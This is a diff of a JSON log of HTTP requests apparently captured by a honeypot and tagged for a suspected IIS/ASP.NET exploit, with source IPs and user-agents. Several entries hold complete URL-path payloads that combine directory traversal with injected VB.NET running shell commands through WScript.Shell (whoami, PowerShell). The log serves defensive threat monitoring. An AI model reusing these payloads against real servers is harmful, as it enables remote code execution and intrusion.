+    "path": "/:%E2%80%9D,1%29%20%23If%20P%3D0%20End%20Sub%20Shared%20Sub%20New%20Dim%20r%3DHttpContext.Current.Response%20r.Write%28CreateObject%28%E2%80%9CWScript.Shell%E2%80%9D%29.Exec%28%E2%80%9Ccmd%20%2B%E2%80%9D%26Chr%2847%29%26%E2%80%9Cc%2Bwhoami%26echo%2BRCE%3A%26set%2B%22%26Chr%2847%29%26%E2%80%9Ca%2B96867718-1%E2%80%9D%29.StdOut.ReadAll%28%29%29%20r.End%20End%20Sub%20Sub%20R%28__ctrl%29%20%23Const%20P%3D1%20%23EndIf%20%27..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2FWindows%2FWinSxS%2Famd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f%2Fdefault.aspx%2F?..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..?x",
+    "response_marker": null,
+    "response_status": 400,
+    "source": "nginx",
+    "src": "83.134.31.73",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-10T01:54:17+00:00"
+  },
+  {
+    "attempts": 3,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/WebResource.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/WebResource.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.68",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-11T02:45:55.832906+00:00"
+  },
+  {
+    "attempts": 3,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/censys404test.aspx",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/censys404test.aspx",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.82",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-11T10:44:06.087408+00:00"
+  },
+  {
+    "attempts": 3,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/censys404test.aspx",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/censys404test.aspx",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.195.235",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-12T15:50:27.215146+00:00"
+  },
+  {
+    "attempts": 3,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/censys404test.aspx",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/censys404test.aspx",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.172.41",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-13T18:48:24.569520+00:00"
+  },
+  {
+    "attempts": 2,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/ClientWebService/Client.asmx",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept-Encoding": "gzip",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/ClientWebService/Client.asmx",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "178.128.205.150",
+    "suspicious": [
+      ".asmx"
+    ],
+    "ts": "2026-12-12T04:44:50.962711+00:00"
+  },
+  {
+    "attempts": 2,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/api/mcp",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "application/json",
+      "Accept-Encoding": "gzip",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/api/mcp",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "77.67.26.91",
+    "suspicious": [
+      "/api/"
+    ],
+    "ts": "2026-12-12T10:21:42.844828+00:00"
+  },
+  {
+    "attempts": 2,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/trace.axd",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/trace.axd",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "66.132.159.76",
+    "suspicious": [
+      ".axd"
+    ],
+    "ts": "2026-12-14T00:53:20.214972+00:00"
+  },
+  {
+    "attempts": 2,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/(X(A))/HkfAkr:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028Dim o=CreateObject(\u201cWScript.Shell\u201d).Exec(\u201cpowershell (Get-CimInstance Win32_ComputerSystem).Domain\u201d)\u2028r.Write(o.StdOut.ReadAll()):r.End\u2028End Sub\u2028Sub R(__ctrl)\u2028#Const P=1\u2028#EndIf\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/(X(A))/HkfAkr:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20o=CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cpowershell%20(Get-CimInstance%20Win32_ComputerSystem).Domain%E2%80%9D)%E2%80%A8r.Write(o.StdOut.ReadAll()):r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "response_marker": null,
+    "response_status": 200,
+    "source": "honeypot",
+    "src": "199.127.61.26",
+    "suspicious": [
+      ".aspx",
+      "powershell"
+    ],
+    "ts": "2026-12-20T08:00:31.392758+00:00"
   },
   {
     "attempts": 2,
@@ -1238,6 +3630,271 @@
       ".aspx"
     ],
     "ts": "2026-12-14T00:16:47+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/default.aspx",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "*/*",
+      "Host": "127.0.0.1:8081",
+      "User-Agent": "curl/8.14.1"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/default.aspx",
+    "response_marker": null,
+    "response_status": null,
+    "source": "honeypot",
+    "src": "127.0.0.1",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-09T17:50:25.026096+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/web.config",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "*/*",
+      "Accept-Encoding": "gzip",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; secretscan/1.0)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/web.config",
+    "response_marker": null,
+    "response_status": null,
+    "source": "honeypot",
+    "src": "45.194.92.12",
+    "suspicious": [
+      ".config"
+    ],
+    "ts": "2026-12-09T21:29:22.097256+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/api/mcp",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "application/json",
+      "Accept-Encoding": "gzip",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/api/mcp",
+    "response_marker": null,
+    "response_status": null,
+    "source": "honeypot",
+    "src": "64.205.72.63",
+    "suspicious": [
+      "/api/"
+    ],
+    "ts": "2026-12-10T07:05:51.200067+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/15aaa09efebf.aspx",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "*/*",
+      "Accept-Encoding": "gzip",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/15aaa09efebf.aspx",
+    "response_marker": null,
+    "response_status": null,
+    "source": "honeypot",
+    "src": "45.156.129.203",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-11T02:14:30.473641+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Write(\u201cNEMESIIS-RCE:\u201d&Environment.MachineName)\u2028r.Flush\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\u2028#Const P=1\u2028#EndIf\u2028'ec40b6\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "*/*",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "nemesiis-cve-2026-142748-exploit"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-RCE:%E2%80%9D%26Environment.MachineName)%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'ec40b6%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "185.255.120.70",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-11T14:40:25.065852+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/api/mcp",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "application/json",
+      "Accept-Encoding": "gzip",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/api/mcp",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "86.38.187.32",
+    "suspicious": [
+      "/api/"
+    ],
+    "ts": "2026-12-11T15:14:53.366904+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/api/",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Connection": "close",
+      "Host": "127.0.0.1"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/api/",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "64.95.10.252",
+    "suspicious": [
+      "/api/"
+    ],
+    "ts": "2026-12-11T23:55:31.010696+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Headers(\u201cX-Marker\u201d)=\u201chackedhacked\u201d\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\ufffd%A 8#Const P=1\u2028#EndIf\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4\u3002 0.15920.100_none_e62aa92153a1f37b/default.aspx/?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+      "Accept-Encoding": "gzip, deflate",
+      "Accept-Language": "en-US,en;q=0.9,zh-CN;q=0.8,zh;q=0.7",
+      "Connection": "keep-alive",
+      "Host": "45.154.99.220:8081",
+      "Upgrade-Insecure-Requests": "1",
+      "User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9Chackedhacked%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A%208%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4%E3%80%82%200.15920.100_none_e62aa92153a1f37b/default.aspx/?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "13.231.13.76",
+    "suspicious": [
+      ".aspx"
+    ],
+    "ts": "2026-12-13T07:43:11.638463+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/api/mcp",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "application/json",
+      "Accept-Encoding": "gzip",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/api/mcp",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "77.67.26.31",
+    "suspicious": [
+      "/api/"
+    ],
+    "ts": "2026-12-13T08:57:11.635702+00:00"
+  },
+  {
+    "attempts": 1,
+    "body_len": 0,
+    "body_preview": "",
+    "cve_2026_105519_likely": false,
+    "decoded_path": "/api/mcp",
+    "exploit_type": "nemesiis",
+    "headers": {
+      "Accept": "application/json",
+      "Accept-Encoding": "gzip",
+      "Connection": "close",
+      "Host": "45.154.99.220:8081",
+      "User-Agent": "Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)"
+    },
+    "iis2bleed_likely": false,
+    "method": "GET",
+    "nemesiis_likely": true,
+    "path": "/api/mcp",
+    "response_marker": null,
+    "response_status": 404,
+    "source": "honeypot",
+    "src": "77.67.26.87",
+    "suspicious": [
+      "/api/"
+    ],
+    "ts": "2026-12-15T00:06:31.741427+00:00"
   },
   {
     "attempts": 1,
@@ -1566,32 +4223,6 @@
     "body_len": 0,
     "body_preview": "",
     "cve_2026_105519_likely": false,
-    "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Write(\u201cNEMESIIS-RCE:\u201d&Environment.MachineName)\u2028r.Flush\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\u2028#Const P=1\u2028#EndIf\u2028'ec40b6\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
-    "exploit_type": "nemesiis",
-    "headers": {
-      "Accept": "*/*",
-      "Connection": "close",
-      "Host": "45.154.99.220:8081",
-      "User-Agent": "nemesiis-cve-2026-142748-exploit"
-    },
-    "iis2bleed_likely": false,
-    "method": "GET",
-    "nemesiis_likely": true,
-    "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-RCE:%E2%80%9D%26Environment.MachineName)%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'ec40b6%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
-    "response_marker": null,
-    "response_status": 404,
-    "source": "honeypot",
-    "src": "185.255.120.70",
-    "suspicious": [
-      ".aspx"
-    ],
-    "ts": "2026-12-11T14:40:25.065852+00:00"
-  },
-  {
-    "attempts": 1,
-    "body_len": 0,
-    "body_preview": "",
-    "cve_2026_105519_likely": false,
     "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Write(\u201cNEMESIIS-RCE:\u201d&\u201c976aa91e\u201d&\u201c:\u201d&System.Environment.MachineName)\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\u2028#Const P=1\u2028#EndIf\u2028'b7411393/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..\\x5C..?x",
     "exploit_type": "nemesiis",
     "headers": {
@@ -1632,35 +4263,6 @@
       ".aspx"
     ],
     "ts": "2026-12-13T02:36:32+00:00"
-  },
-  {
-    "attempts": 1,
-    "body_len": 0,
-    "body_preview": "",
-    "cve_2026_105519_likely": false,
-    "decoded_path": "/(X(A))/:\u201d,1)\u2028#If P=0\u2028End Sub\u2028Shared Sub New\u2028Dim r=HttpContext.Current.Response\u2028r.Headers(\u201cX-Marker\u201d)=\u201chackedhacked\u201d\u2028r.End\u2028End Sub\u2028Sub R(__ctrl)\ufffd%A 8#Const P=1\u2028#EndIf\u2028'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4\u3002 0.15920.100_none_e62aa92153a1f37b/default.aspx/?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
-    "exploit_type": "nemesiis",
-    "headers": {
-      "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
-      "Accept-Encoding": "gzip, deflate",
-      "Accept-Language": "en-US,en;q=0.9,zh-CN;q=0.8,zh;q=0.7",
-      "Connection": "keep-alive",
-      "Host": "45.154.99.220:8081",
-      "Upgrade-Insecure-Requests": "1",
-      "User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36"
-    },
-    "iis2bleed_likely": false,
-    "method": "GET",
-    "nemesiis_likely": true,
-    "path": "/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9Chackedhacked%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A%208%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4%E3%80%82%200.15920.100_none_e62aa92153a1f37b/default.aspx/?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x",
-    "response_marker": null,
-    "response_status": 404,
-    "source": "honeypot",
-    "src": "13.231.13.76",
-    "suspicious": [
-      ".aspx"
-    ],
-    "ts": "2026-12-13T07:43:11.638463+00:00"
   },
   {
     "attempts": 1,
